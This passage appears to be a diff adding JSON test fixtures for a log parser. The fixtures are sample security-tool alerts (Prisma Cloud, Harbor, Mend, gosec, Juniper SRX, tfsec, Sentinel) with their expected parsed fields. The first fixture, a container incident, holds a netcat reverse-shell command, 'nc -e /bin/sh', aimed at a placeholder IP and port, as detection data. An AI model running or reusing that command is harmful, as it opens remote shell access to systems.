+    "line": "{\"_id\":\"6600a1f2c3d4e5f60718293a\",\"type\":\"incident\",\"category\":\"reverseShell\",\"severity\":\"high\",\"time\":\"2025-03-11T14:02:13.123Z\",\"hostname\":\"ip-10-14-22-31.us-east-2.compute.internal\",\"containerId\":\"8c1f2e3d4a5b6c7d8e9f0112233445566778899aabbccddeeff001122334455\",\"imageName\":\"registry.acme.com/payments-api:1.4.2\",\"profileId\":\"registry.acme.com/payments-api:1.4.2_storefront\",\"cluster\":\"acme-prod-use2\",\"namespace\":\"storefront\",\"attackTechniques\":[\"execution\",\"commandAndControl\",\"lateralMovement\"],\"acknowledged\":false,\"msg\":\"/usr/bin/nc spawned a shell with a socket attached to 203.0.113.200:4444 (reverse shell)\",\"audits\":[{\"_id\":\"6600a1f2c3d4e5f607182939\",\"type\":\"processes\",\"time\":\"2025-03-11T14:02:13.101Z\",\"user\":\"root\",\"processPath\":\"/usr/bin/nc\",\"command\":\"nc -e /bin/sh 203.0.113.200 4444\",\"effect\":\"alert\"}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parsePrismaCloudJson",
+    "line": "{\"id\":\"P-1148223\",\"status\":\"open\",\"reason\":\"NEW_ALERT\",\"firstSeen\":1741701733512,\"lastSeen\":1741701733512,\"alertTime\":1741701733512,\"lastUpdated\":1741701740221,\"policy\":{\"policyId\":\"aa0b1b5e-7a1c-4d2e-9f3a-8b4c5d6e7f80\",\"name\":\"AWS S3 bucket publicly accessible\",\"policyType\":\"config\",\"severity\":\"high\",\"description\":\"This policy identifies S3 buckets that are publicly accessible via ACL or bucket policy.\",\"recommendation\":\"1. Log in to the AWS console 2. Go to the S3 dashboard ...\",\"labels\":[\"PCI-DSS\",\"CIS-AWS-1.5\"],\"remediable\":true,\"deleted\":false},\"resource\":{\"rrn\":\"rrn::bucket:us-east-1:123456789012:d41d8cd98f00b204e9800998ecf8427e:acme-prod-db-backups\",\"id\":\"arn:aws:s3:::acme-prod-db-backups\",\"name\":\"acme-prod-db-backups\",\"account\":\"acme-prod-aws\",\"accountId\":\"123456789012\",\"cloudType\":\"aws\",\"region\":\"us-east-1\",\"regionId\":\"us-east-1\",\"resourceType\":\"BUCKET\",\"resourceApiName\":\"aws-s3api-get-bucket-acl\",\"cloudServiceName\":\"Amazon S3\",\"url\":\"https://app2.prismacloud.io/inventory/...\"}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "harbor-registry-json",
+    "line": "{\"type\":\"SCANNING_COMPLETED\",\"occur_at\":1784020353,\"operator\":\"auto\",\"event_data\":{\"resources\":[{\"digest\":\"sha256:6f1cd7d18a1e34a0b8ec13c0d0a9c31f2b5a1e7f3c8d9b0a1e2f3c4d5b6a7980\",\"tag\":\"1.4.2\",\"resource_url\":\"harbor.corp.example.com/library/api-gateway:1.4.2\",\"scan_overview\":{\"application/vnd.security.vulnerability.report; v=1.1\":{\"report_id\":\"9a63f1e2-4c58-4b1d-9e77-0f2b3c4d5e6a\",\"scan_status\":\"Success\",\"severity\":\"Critical\",\"duration\":41,\"summary\":{\"total\":37,\"fixable\":19,\"summary\":{\"Critical\":2,\"High\":9,\"Medium\":21,\"Low\":5}},\"start_time\":\"2026-07-14T09:11:52Z\",\"end_time\":\"2026-07-14T09:12:33Z\",\"scanner\":{\"name\":\"Trivy\",\"vendor\":\"Aqua Security\",\"version\":\"v0.52.2\"}}}}],\"repository\":{\"date_created\":1751000000,\"name\":\"api-gateway\",\"namespace\":\"library\",\"repo_full_name\":\"library/api-gateway\",\"repo_type\":\"private\"}}}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "mend-json",
+    "line": "{\"type\":\"SECURITY_VULNERABILITY\",\"level\":\"MAJOR\",\"library\":{\"keyUuid\":\"2c7b1f80-59a4-4a3e-8f2b-1d9c0e3a4b56\",\"keyId\":40219884,\"filename\":\"log4j-core-2.14.1.jar\",\"name\":\"log4j-core-2.14.1.jar\",\"groupId\":\"org.apache.logging.log4j\",\"artifactId\":\"log4j-core\",\"version\":\"2.14.1\",\"type\":\"MAVEN_ARTIFACT\",\"sha1\":\"cf0f5b0f7e1e2f57bd8b5f7f7bbd0c3e5f01a2b3\"},\"project\":\"payments-api\",\"projectId\":9876543,\"product\":\"Acme Platform\",\"productId\":221144,\"vulnerability\":{\"name\":\"CVE-2021-44228\",\"type\":\"CVE\",\"description\":\"Apache Log4j2 JNDI features do not protect against attacker controlled LDAP endpoints.\",\"score\":9.8,\"severity\":\"high\",\"publishDate\":\"2021-12-10\",\"url\":\"https://www.mend.io/vulnerability-database/CVE-2021-44228\",\"cvss3Severity\":\"critical\",\"cvss3Score\":\"10.0\",\"scoreMetadataVector\":\"AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H\"},\"date\":\"2026-07-14\",\"modifiedDate\":\"2026-07-14\",\"description\":\"Vulnerable library log4j-core-2.14.1.jar found in project payments-api\",\"alertUuid\":\"a1b2c3d4-5e6f-4708-9a1b-2c3d4e5f6071\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseGoSecJson",
+    "line": "{\"Golang errors\":{},\"Issues\":[{\"severity\":\"HIGH\",\"confidence\":\"HIGH\",\"cwe\":{\"id\":\"22\",\"url\":\"https://cwe.mitre.org/data/definitions/22.html\"},\"rule_id\":\"G304\",\"details\":\"Potential file inclusion via variable\",\"file\":\"/build/src/github.com/acme/api/handlers/upload.go\",\"code\":\"141: \\tf, err := os.Open(filepath.Join(baseDir, r.URL.Query().Get(\\\"name\\\")))\\n\",\"line\":\"142\",\"column\":\"14\",\"nosec\":false,\"suppressions\":null}],\"Stats\":{\"files\":214,\"lines\":38472,\"nosec\":0,\"found\":7},\"GosecVersion\":\"2.20.0\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "parseJuniperSRXJson",
+    "line": "{\"event-time\":\"2026-07-14T09:12:33.421Z\",\"hostname\":\"srx-edge-01\",\"event-tag\":\"RT_FLOW_SESSION_DENY\",\"source-address\":\"203.0.113.45\",\"source-port\":\"51022\",\"destination-address\":\"10.4.20.15\",\"destination-port\":\"445\",\"connection-tag\":\"0\",\"service-name\":\"junos-smb\",\"protocol-id\":\"6\",\"icmp-type\":\"0\",\"policy-name\":\"deny-inbound-smb\",\"source-zone-name\":\"untrust\",\"destination-zone-name\":\"trust\",\"application\":\"UNKNOWN\",\"nested-application\":\"UNKNOWN\",\"username\":\"N/A\",\"roles\":\"N/A\",\"packet-incoming-interface\":\"ge-0/0/0.0\",\"encrypted\":\"No\",\"reason\":\"policy deny\",\"session-id-32\":\"0\"}",
+    "wantFields": {
+      "category": "*"
+    },
+    "wantSourceIp": "203.0.113.45"
+  },
+  {
+    "label": "parseTfsecJson",
+    "line": "{\"results\":[{\"rule_id\":\"AVD-AWS-0086\",\"long_id\":\"aws-s3-block-public-acls\",\"rule_description\":\"S3 Access block should block public ACL\",\"rule_provider\":\"aws\",\"rule_service\":\"s3\",\"impact\":\"PUBLIC ACLs on buckets can allow public access\",\"resolution\":\"Enable blocking any PUBLIC access\",\"links\":[\"https://aquasecurity.github.io/tfsec/v1.28.13/checks/aws/s3/block-public-acls/\",\"https://registry.terraform.io/providers/hashicorp/aws/latest/docs/resources/s3_bucket_public_access_block\"],\"description\":\"No public access block so not blocking public acls\",\"severity\":\"HIGH\",\"warning\":false,\"status\":0,\"resource\":\"aws_s3_bucket.artifacts\",\"location\":{\"filename\":\"/build/terraform/modules/storage/main.tf\",\"start_line\":12,\"end_line\":18}}]}",
+    "wantFields": {
+      "category": "*"
+    }
+  },
+  {
+    "label": "sentinel-security-event",
+    "line": "{\"TenantId\":\"9f4b2c11-7d3e-4a58-b0c9-1e2f3a4b5c6d\",\"TimeGenerated\":\"2026-07-14T09:12:33.4567890Z\",\"SourceSystem\":\"OpsManager\",\"Account\":\"CORP\\\\t.okafor\",\"AccountType\":\"User\",\"Computer\":\"DC01.corp.example.com\",\"EventSourceName\":\"Microsoft-Windows-Security-Auditing\",\"Channel\":\"Security\",\"Task\":13824,\"Level\":\"8\",\"EventData\":\"\",\"EventID\":4720,\"Activity\":\"4720 - A user account was created.\",\"SubjectUserSid\":\"S-1-5-21-1004336348-1177238915-682003330-1104\",\"SubjectUserName\":\"t.okafor\",\"SubjectDomainName\":\"CORP\",\"SubjectLogonId\":\"0x3e7a1\",\"TargetUserName\":\"svc_deploy\",\"TargetDomainName\":\"CORP\",\"TargetSid\":\"S-1-5-21-1004336348-1177238915-682003330-19022\",\"SamAccountName\":\"svc_deploy\",\"DisplayName\":\"-\",\"UserPrincipalName\":\"-\",\"Type\":\"SecurityEvent\"}",
+    "wantFields": {
+      "category": "*"
+    }
+  }
+]
